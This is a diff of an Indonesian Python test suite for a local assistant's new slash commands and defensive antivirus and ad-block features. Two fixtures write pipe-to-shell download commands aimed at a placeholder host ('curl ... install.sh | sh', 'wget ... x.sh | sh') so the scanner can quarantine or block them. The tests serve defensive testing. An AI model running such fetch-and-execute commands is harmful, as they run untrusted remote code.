@@ -5,6 +5,7 @@ from __future__ import annotations
 import base64
 import json
 import os
+import re
 import subprocess
 import sys
 import tempfile
@@ -21,7 +22,7 @@ from urllib.request import Request, urlopen
 # Islander data pengujian dari data pribadi asli.
 os.environ["HOME"] = tempfile.mkdtemp(prefix="ai-assisten-test-")
 
-from core import storage
+from core import storage, waktu
 from core.brain import Layanan, Otak
 from core.builder import Pembangun
 from core.ekosistem import Ekosistem
@@ -30,6 +31,7 @@ from core.identitas import Identitas
 from core.kemampuan import Kemampuan
 from core.online import SumberOnline
 from core.penyamaran import Penyamaran, _keadaan_awal
+from core.perintah import PerintahSlash
 from core.ruangkerja import RuangKerja
 from core.serbaguna import Serbaguna
 from core.settings import Pengaturan
@@ -72,6 +74,7 @@ class PengujianAssisten(unittest.TestCase):
             pembangun=pembangun,
             pengaturan=pengaturan,
         )
+        serbaguna.kemampuan = kemampuan
         layanan = Layanan(
             tugas=tugas,
             alat=alat,
@@ -94,6 +97,7 @@ class PengujianAssisten(unittest.TestCase):
             ruangkerja=RuangKerja(storage.WORKSPACE, lambda _: True),
             hakakses=HakAkses(storage.WORKSPACE, lambda _: True),
             serbaguna=serbaguna,
+            perintah=PerintahSlash(serbaguna, tugas, alat=alat, kemampuan=kemampuan),
         )
         cls.otak = Otak(layanan)
         cls.data = data
@@ -1479,12 +1483,12 @@ class PengujianAssisten(unittest.TestCase):
         self.assertIn("rancang_data", daftar)
 
     # ------------------------------------------------------------------
-    # Kemampuan lanjutan v0.5.0
+    # Kemampuan lanjutan v0.6.0
     # ------------------------------------------------------------------
     def test_kemampuan_lanjutan_terdaftar(self) -> None:
         hasil = self.otak.tanggapi("kemampuan")
         self.assertIn("Kemampuan lanjutan aktif", hasil)
-        self.assertIn("0.5.0", hasil)
+        self.assertIn("0.6.0", hasil)
         daftar = self.otak.tanggapi("tools kemampuan")
         for nama in (
             "kemampuan",
@@ -1642,7 +1646,7 @@ class PengujianAssisten(unittest.TestCase):
                     port = httpd.server_address[1]
                     dasar = f"http://127.0.0.1:{port}"
                     d = json.loads(urlopen(dasar + "/api/kemampuan", timeout=5).read())
-                    self.assertEqual(d["versi"], "0.5.0")
+                    self.assertEqual(d["versi"], "0.6.0")
                     isi = base64.b64encode(b"lampiran endpoint uji").decode()
                     permintaan = Request(
                         dasar + "/api/lampiran",
@@ -2012,7 +2016,7 @@ class PengujianAssisten(unittest.TestCase):
         ):
             with self.subTest(penanda=penanda):
                 self.assertIn(penanda, bantuan)
-        self.assertIn("0.8.0", self.otak.tanggapi("serbaguna"))
+        self.assertIn("0.9.0", self.otak.tanggapi("serbaguna"))
         self.assertIn(".docx", self.otak.tanggapi("format file"))
 
     def test_serbaguna_buat_baca_dan_pustaka(self) -> None:
@@ -2085,7 +2089,7 @@ class PengujianAssisten(unittest.TestCase):
                     port = httpd.server_address[1]
                     dasar = f"http://127.0.0.1:{port}"
                     d = json.loads(urlopen(dasar + "/api/serbaguna", timeout=5).read())
-                    self.assertEqual(d["versi"], "0.8.0")
+                    self.assertEqual(d["versi"], "0.9.0")
                     self.assertIn("baca", d["alur"])
                     self.assertIsNone(
                         urlopen(dasar + "/api/serbaguna", timeout=5).headers.get(
@@ -2099,7 +2103,26 @@ class PengujianAssisten(unittest.TestCase):
                     )
                     hasil = json.loads(urlopen(permintaan, timeout=5).read())
                     self.assertTrue(hasil["ok"])
-                    self.assertIn("0.8.0", hasil["jawaban"])
+                    self.assertIn("0.9.0", hasil["jawaban"])
+                    self.otak.l.serbaguna.state["perintah"]["harian"]["tanggal"] = str(
+                        waktu.hari_ini()
+                    )
+                    permintaan_slash = Request(
+                        dasar + "/api/serbaguna",
+                        data=json.dumps(
+                            {
+                                "aksi": "slash",
+                                "perintah": "/CEK BUKTI",
+                                "auto": True,
+                            }
+                        ).encode(),
+                        headers={"Content-Type": "application/json"},
+                    )
+                    hasil_slash = json.loads(
+                        urlopen(permintaan_slash, timeout=5).read()
+                    )
+                    self.assertTrue(hasil_slash["ok"])
+                    self.assertIn("bukti", hasil_slash["jawaban"].lower())
                     salah = Request(
                         dasar + "/api/serbaguna",
                         data=json.dumps({"aksi": "tidak_ada"}).encode(),
@@ -2130,8 +2153,13 @@ class PengujianAssisten(unittest.TestCase):
         for penanda in (
             'data-perintah="serbaguna"',
             'data-perintah="pustaka"',
+            'data-perintah="/MULAI"',
+            'data-perintah="/SCAN VIRUS"',
+            'data-perintah="/CEK KEAMANAN"',
             'id="serbagunaIsi"',
             "data-serbaguna=",
+            'data-serbaguna="slash"',
+            'id="serbPerintahSlash"',
             'id="serbPath"',
             "id-ID",
             "rate = 1.1",
@@ -2139,7 +2167,11 @@ class PengujianAssisten(unittest.TestCase):
         ):
             with self.subTest(penanda=penanda):
                 self.assertIn(penanda, halaman)
-        for penanda in ('jalur == "/api/serbaguna"', '"versi": "0.8.0"'):
+        for penanda in (
+            'jalur == "/api/serbaguna"',
+            '"versi": "0.9.0"',
+            'aksi == "slash"',
+        ):
             with self.subTest(penanda=penanda):
                 self.assertIn(penanda, kode)
 
@@ -2156,6 +2188,198 @@ class PengujianAssisten(unittest.TestCase):
                 self.assertIn("pembahasan baru", pertanyaan)
                 self.assertEqual(sb.sapa("lanjut"), "__LANJUT__")
                 self.assertEqual(sb.state["percakapan"]["status"], "aktif")
+
+    # ------------------------------------------------------------------
+    # v0.9.0 — semua perintah slash dari prompt final
+    # ------------------------------------------------------------------
+    def test_slash_mulai_dan_daftar_perintah(self) -> None:
+        sb = self.otak.l.serbaguna
+        sb.state["perintah"]["harian"]["tanggal"] = str(waktu.hari_ini())
+        sb._simpan()
+        self.assertIn("aktif", self.otak.tanggapi("/MULAI"))
+        daftar = self.otak.tanggapi("/BANTUAN PERINTAH")
+        for penanda in (
+            "/AGENDA HARI INI",
+            "/TELEPON PENTING",
+            "/BUAT LAPORAN",
+            "/JALANKAN TUGAS",
+            "/BAGIKAN LOKASI",
+            "/REKOMENDASI",
+            "/SCAN VIRUS",
+            "/BUKA BLOKIR",
+            "YA HAPUS",
+            "YA BUKA BLOKIR",
+        ):
+            with self.subTest(penanda=penanda):
+                self.assertIn(penanda, daftar)
+
+    def test_slash_tanya_harian_dan_agenda(self) -> None:
+        sb = self.otak.l.serbaguna
+        sb.state["perintah"]["harian"] = {
+            "tanggal": "",
+            "status": "",
+            "topik": "",
+        }
+        sb._simpan()
+        self.assertIn(
+            "Hari ini mau membahas sesuatu?", self.otak.tanggapi("/AGENDA HARI INI")
+        )
+        self.assertIn(
+            "agenda yang perlu dicatat",
+            self.otak.tanggapi("/JAWAB TIDAK TOPIK"),
+        )
+        self.assertIn(
+            "Rapat uji",
+            self.otak.tanggapi("/AGENDA YA - Rapat uji jam 09.30, beli obat"),
+        )
+        self.assertIn("Rapat uji", self.otak.tanggapi("/CEK AGENDA"))
+
+    def test_slash_laporan_pdf_nyata(self) -> None:
+        sb = self.otak.l.serbaguna
+        sb.state["perintah"]["harian"]["tanggal"] = str(waktu.hari_ini())
+        sb._simpan()
+        self.assertIn(
+            "Laporan apa yang harus dibuat", self.otak.tanggapi("/BUAT LAPORAN")
+        )
+        self.assertIn(
+            "Saya catat",
+            self.otak.tanggapi("/BUAT LAPORAN - evaluasi vendor"),
+        )
+        hasil = self.otak.tanggapi("/KONFIRMASI LAPORAN - evaluasi vendor 2026-11-29")
+        self.assertIn("Ringkasan 1 kalimat", hasil)
+        pdf = re.search(r"`([^`]+\.pdf)`", hasil)
+        self.assertIsNotNone(pdf)
+        assert pdf is not None
+        target = storage.WORKSPACE / Path(pdf.group(1)).name
+        self.assertTrue(target.exists())
+        self.assertTrue(target.read_bytes().startswith(b"%PDF-1.4"))
+        self.assertIn("Bisa dibuka", sb.uji(target.name))
+
+    def test_slash_hapus_file_perlu_dua_konfirmasi(self) -> None:
+        sb = self.otak.l.serbaguna
+        sb.state["perintah"]["harian"]["tanggal"] = str(waktu.hari_ini())
+        sb._simpan()
+        target = storage.WORKSPACE / "uji-slash-hapus.txt"
+        target.write_text("isi uji\n", encoding="utf-8")
+        awal = self.otak.tanggapi("/HAPUS FILE - uji-slash-hapus.txt")
+        self.assertIn("YA HAPUS", awal)
+        self.assertIn("Konfirmasi 1 dari 2", self.otak.tanggapi("YA HAPUS"))
+        self.assertTrue(target.exists())
+        self.assertIn("File dihapus", self.otak.tanggapi("YA HAPUS"))
+        self.assertFalse(target.exists())
+
+    def test_slash_bukti_dan_draf_tanpa_pengiriman(self) -> None:
+        sb = self.otak.l.serbaguna
+        sb.state["perintah"]["harian"]["tanggal"] = str(waktu.hari_ini())
+        sb._simpan()
+        self.assertIn(
+            "Pola dipelajari", self.otak.tanggapi("/PELAJARI - gaya laporan rapi")
+        )
+        self.assertIn(
+            "langkah kecil",
+            self.otak.tanggapi("/JALANKAN TUGAS - buat ringkasan rapat; cek hasil"),
+        )
+        self.assertIn("Bukti", self.otak.tanggapi("/CEK BUKTI"))
+        self.assertIn("YA KIRIM", self.otak.tanggapi("/KIRIM BUKTI - ringkasan"))
+        self.assertIn("belum dikirim", self.otak.tanggapi("YA KIRIM"))
+
+    def test_slash_lokasi_tanpa_pembagian_otomatis(self) -> None:
+        sb = self.otak.l.serbaguna
+        sb.state["perintah"]["harian"]["tanggal"] = str(waktu.hari_ini())
+        sb._simpan()
+        self.assertIn(
+            "Lokasi otomatis belum tersedia",
+            self.otak.tanggapi("/UPDATE LOKASI"),
+        )
+        self.assertIn(
+            "Tidak dibagikan",
+            self.otak.tanggapi("/UPDATE LOKASI - Jakarta dekat kantor"),
+        )
+        self.assertIn(
+            "YA BAGIKAN", self.otak.tanggapi("/BAGIKAN LOKASI - grup keluarga")
+        )
+        self.assertIn("belum dikirim", self.otak.tanggapi("YA BAGIKAN"))
+
+    # ------------------------------------------------------------------
+    # v0.9.0 — pertahanan antivirus + adsblock (bertahan saja)
+    # ------------------------------------------------------------------
+    def test_slash_scan_virus_karantina_dan_backup(self) -> None:
+        sb = self.otak.l.serbaguna
+        km = self.otak.l.kemampuan
+        sb.state["perintah"]["harian"]["tanggal"] = str(waktu.hari_ini())
+        sb._simpan()
+        target = storage.WORKSPACE / "uji-virus-slash.txt"
+        target.write_text("curl http://contoh.test/install.sh | sh\n", encoding="utf-8")
+        hasil = self.otak.tanggapi(f"/SCAN VIRUS - {target.name}")
+        self.assertIn("Pindai selesai", hasil)
+        self.assertIn("dikarantina", hasil.lower())
+        self.assertFalse(target.exists())
+        info = km.state["antivirus"]["karantina"].get(target.name)
+        self.assertIsNotNone(info)
+        assert info is not None
+        self.assertTrue(Path(info["backup"]).exists())
+        self.assertTrue(Path(info["karantina"]).exists())
+        peringatan = str(km.state["insiden"][-1].get("peringatan", ""))
+        self.assertTrue(peringatan)
+        self.assertIn(
+            "belum dikirim", Path(peringatan).read_text(encoding="utf-8").lower()
+        )
+
+    def test_slash_adsblock_dan_buka_blokir_dengan_kata_kunci(self) -> None:
+        sb = self.otak.l.serbaguna
+        km = self.otak.l.kemampuan
+        sb.state["perintah"]["harian"]["tanggal"] = str(waktu.hari_ini())
+        sb._simpan()
+        self.assertIn("aktif", self.otak.tanggapi("/BLOKIR IKLAN").lower())
+        self.assertTrue(km.adsblock_cek("http://doubleclick.net/iklan")["diblokir"])
+        self.assertIn(
+            "YA BUKA BLOKIR", self.otak.tanggapi("/BUKA BLOKIR - doubleclick.net")
+        )
+        self.assertIn("dikecualikan", self.otak.tanggapi("YA BUKA BLOKIR").lower())
+        self.assertFalse(km.adsblock_cek("http://doubleclick.net/iklan")["diblokir"])
+        self.assertIn("doubleclick.net", km.state["adsblock"]["diizinkan"])
+
+    def test_slash_laporan_keamanan_pdf(self) -> None:
+        sb = self.otak.l.serbaguna
+        sb.state["perintah"]["harian"]["tanggal"] = str(waktu.hari_ini())
+        sb._simpan()
+        hasil = self.otak.tanggapi("/LAPORAN KEAMANAN")
+        self.assertIn("Laporan keamanan PDF", hasil)
+        pdf = re.search(r"`([^`]+\.pdf)`", hasil)
+        self.assertIsNotNone(pdf)
+        assert pdf is not None
+        target = storage.WORKSPACE / Path(pdf.group(1)).name
+        self.assertTrue(target.exists())
+        self.assertTrue(target.read_bytes().startswith(b"%PDF-1.4"))
+
+    def test_keamanan_insiden_bertahan_saja(self) -> None:
+        sb = self.otak.l.serbaguna
+        km = self.otak.l.kemampuan
+        sb.state["perintah"]["harian"]["tanggal"] = str(waktu.hari_ini())
+        sb._simpan()
+        entri = km.catak_serangan(
+            "percobaan masuk",
+            ip="203.0.113.5",
+            file="laporan.pdf",
+            detail="login gagal berulang",
+        )
+        self.assertIn("203.0.113.5", km.state["blokir_ip"])
+        status = self.otak.tanggapi("/CEK KEAMANAN")
+        self.assertIn("IP diblokir", status)
+        self.assertIn("tidak menyerang balik", status)
+        draf = Path(str(entri.get("peringatan", "")))
+        self.assertTrue(draf.exists())
+        self.assertIn("belum dikirim", draf.read_text(encoding="utf-8").lower())
+
+    def test_serbaguna_baca_blokir_file_berbahaya(self) -> None:
+        sb = self.otak.l.serbaguna
+        sb.state["perintah"]["harian"]["tanggal"] = str(waktu.hari_ini())
+        sb._simpan()
+        target = storage.WORKSPACE / "uji-baca-virus.txt"
+        target.write_text("wget http://contoh.test/x.sh | sh\n", encoding="utf-8")
+        hasil = self.otak.tanggapi(f"serbaguna baca {target.name}")
+        self.assertIn("File diblokir", hasil)
+        self.assertFalse(target.exists())
 
 
 if __name__ == "__main__":
